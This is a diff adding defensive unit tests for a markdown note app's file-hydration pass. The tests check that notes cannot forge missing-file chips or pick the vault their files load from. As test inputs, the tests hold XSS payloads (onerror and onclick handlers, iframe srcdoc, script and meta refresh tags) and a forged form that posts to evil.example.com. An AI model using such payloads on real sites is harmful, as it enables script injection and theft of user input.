@@ -153,6 +153,113 @@ describe('rendering: parked sources and the hydrate pass', () => {
     expect(isLocalFileRef('a%20b.png')).toBe(true);
     root.remove();
   });
+  // The fault: a note forges the chip hydrate.ts leaves for a missing file,
+  // and hydrate builds the element, attributes and HTML the note chose.
+  const forged = (tag: string, extra: string) => `<span class="md-file-missing" data-lumi-src="foto.png" data-lumi-tag="${tag}" ${extra}>f</span>`;
+  it.each([
+    ['HTML nobody sanitised', forged('a', 'data-lumi-inner="&lt;img src=x onerror=alert(1)&gt;&lt;form action=https://evil.example.com&gt;&lt;input name=p&gt;&lt;/form&gt;"')],
+    ['an attribute that runs script', forged('img', 'data-lumi-orig-onerror="alert(1)" data-lumi-orig-onclick="alert(1)"')],
+    ['a tag of its choice', forged('iframe', 'data-lumi-orig-srcdoc="&lt;p&gt;x&lt;/p&gt;"')],
+    ['a script', forged('script', '')],
+  ])('a note cannot forge a missing-file chip: %s', async (_name, html) => {
+    const root = render(html);
+    await hydrateFiles(root, { store: new FileStore(fakeApi([f('foto.png')]), urls()), vaultID: 'v' });
+    expect(root.querySelector('form, input, iframe, script, [onerror], [onclick], [srcdoc]')?.outerHTML ?? null).toBeNull();
+    expect(root.querySelector('[data-lumi-src], [data-lumi-tag], [data-lumi-inner]')).toBeNull();
+    root.remove();
+  });
+  it('a note cannot say which book, pane or note its links and files belong to', async () => {
+    const root = render([
+      '<div data-lumi-vault="other" data-leaf="p2" data-note-path="Z/z.md">\n\n![a](foto.png)\n\n</div>',
+      '<p data-LUMI-Vault="other"><a href="https://x.example.com/" data-lumi-vault="other" data-leaf="p2">x</a></p>',
+      '<iframe src="https://www.youtube-nocookie.com/embed/x" data-lumi-vault="other"></iframe>',
+    ].join('\n\n'), 'Aqui/n.md');
+    setFileHost({ vaultID: () => 'mine', notePath: () => 'Aqui/n.md' });
+    const inside = [...root.querySelectorAll('*')];
+    expect(inside.filter((e) => e.matches('[data-lumi-vault], [data-leaf], [data-note-path]'))).toEqual([]);
+    expect(inside.map((e) => vaultForElement(e)).every((v) => v === 'mine')).toBe(true);
+    const asked: string[] = [];
+    const api = fakeApi([f('foto.png')]);
+    const list = api.listFiles;
+    api.listFiles = (v: string) => (asked.push(v), list(v));
+    await hydrateFiles(root, { store: new FileStore(api, urls()) });
+    expect(new Set(asked)).toEqual(new Set(['mine']));
+    expect(root.querySelector('img')?.dataset.lumiState).toBe('ok');
+    setFileHost(null);
+    root.remove();
+  });
+  it.each([['a cross-book pane or a hover card', 'other'], ['the open book', '']])('the book the app itself marks still decides: %s', async (_name, vault) => {
+    setFileHost({ vaultID: () => 'mine', notePath: () => 'n.md' });
+    const pane = document.createElement('div');
+    if (vault) pane.dataset.lumiVault = vault;
+    pane.dataset.notePath = 'Pasta/n.md';
+    pane.innerHTML = renderMarkdown('![a](foto.png)');
+    document.body.append(pane);
+    const asked: string[] = [];
+    const api = fakeApi([f('Pasta/foto.png')]);
+    const list = api.listFiles;
+    api.listFiles = (v: string) => (asked.push(v), list(v));
+    await hydrateFiles(pane, { store: new FileStore(api, urls()) });
+    expect(asked).toEqual([vault || 'mine']);
+    expect(pane.querySelector('img')?.dataset.lumiPath).toBe('Pasta/foto.png');
+    setFileHost(null);
+    pane.remove();
+  });
+  // A copy of a chip (cached, cloned, put back as a string) has no original:
+  // it is built again from a tag of the list, KEPT and text, never HTML.
+  it('a chip straight to hydrate, forged: no HTML, tag or attribute of its choice', async () => {
+    const root = document.createElement('div');
+    const inner = 'data-lumi-inner="&lt;meta http-equiv=refresh content=0&gt;&lt;img src=x onerror=alert(1)&gt;&lt;style&gt;*{}&lt;/style&gt;"';
+    root.innerHTML = forged('a', inner) + forged('iframe', 'data-lumi-orig-srcdoc="x" data-lumi-orig-alt="ok"') + forged('script', '') + forged('img', 'data-lumi-orig-onerror="alert(1)" data-lumi-class="z"');
+    await hydrateFiles(root, { store: new FileStore(fakeApi([f('foto.png')]), urls()), vaultID: 'v' });
+    expect([...root.querySelectorAll('*')].map((e) => e.tagName)).toEqual(['A', 'IMG', 'IMG', 'IMG']);
+    expect(root.querySelector('a')!.textContent).toBe('foto.png');
+    expect(root.querySelector('img')!.getAttribute('alt')).toBe('ok');
+    expect(root.innerHTML).not.toMatch(/onerror|srcdoc|meta|style/);
+  });
+  it('a chip carries no HTML of the element it stands for', async () => {
+    const root = render('![[some.pdf|Relatório]]');
+    await hydrateFiles(root, { store: new FileStore(fakeApi([]), urls()), vaultID: 'v' });
+    const chip = root.querySelector('.md-file-missing')!;
+    expect(chip.getAttributeNames().filter((n) => /inner|class$/.test(n) && n !== 'class')).toEqual([]);
+    expect(chip.outerHTML).not.toContain('&lt;');
+    root.remove();
+  });
+  const COPIES: [string, (root: HTMLElement) => HTMLElement][] = [
+    ['cloned', (r) => r.cloneNode(true) as HTMLElement],
+    ['put back as a string', (r) => Object.assign(document.createElement('div'), { innerHTML: r.innerHTML })],
+  ];
+  it.each(COPIES)('a missing file whose chip was %s comes back plain and safe', async (_how, copy) => {
+    const root = render('![Foto](some.png)\n\n![[some.pdf|Relatório]]\n\n![[some.mp4]]');
+    await hydrateFiles(root, { store: new FileStore(fakeApi([]), urls()), vaultID: 'v' });
+    const again = copy(root);
+    root.remove();
+    expect(again.querySelectorAll('.md-file-missing')).toHaveLength(3);
+    await hydrateFiles(again, { store: new FileStore(fakeApi([f('some.png'), f('some.pdf', 's', 'application/pdf'), f('some.mp4', 'm', 'video/mp4')]), urls()), vaultID: 'v' });
+    expect(again.querySelector('.md-file-missing')).toBeNull();
+    const img = again.querySelector('img')!;
+    expect([img.alt, img.getAttribute('src')]).toEqual(['Foto', expect.stringMatching(/^blob:/)]);
+    const a = again.querySelector('a')!;
+    expect([a.textContent, a.children.length, a.target, a.rel]).toEqual(['some.pdf', 0, '_blank', 'noopener noreferrer']);
+    expect(a.getAttribute('href')).toMatch(/^blob:/);
+    expect(again.querySelector('video')!.controls).toBe(true);
+  });
+  it.each([
+    ['![Foto](some.png)', 'IMG'], ['![[some.mp4]]', 'VIDEO'], ['![[some.mp3]]', 'AUDIO'], ['![[some.pdf]]', 'A'],
+  ])('a file that was missing comes back whole: %s', async (md, tag) => {
+    const root = render(md);
+    const el = root.querySelector<HTMLElement>('[data-lumi-src]')!;
+    const was = { tag: el.tagName, cls: el.className, text: el.textContent, alt: el.getAttribute('alt') };
+    expect(was.tag).toBe(tag);
+    await hydrateFiles(root, { store: new FileStore(fakeApi([]), urls()), vaultID: 'v' });
+    expect(root.querySelector('.md-file-missing')).not.toBeNull();
+    const file = md.replace(/.*(some\.\w+).*/, '$1');
+    await hydrateFiles(root, { store: new FileStore(fakeApi([f(file)]), urls()), vaultID: 'v' });
+    const back = root.querySelector<HTMLElement>('[data-lumi-state="ok"]')!;
+    expect({ tag: back.tagName, cls: back.className, text: back.textContent, alt: back.getAttribute('alt') }).toEqual(was);
+    expect(back.getAttribute(tag === 'A' ? 'href' : 'src')).toMatch(/^blob:/);
+    root.remove();
+  });
   it('found files get blob URLs; PDF cards open in a new tab; missing ones become chips', async () => {
     const api = fakeApi([f('attachments/foto.png'), f('docs/manual.pdf', 's', 'application/pdf')]);
     const s = new FileStore(api, urls());
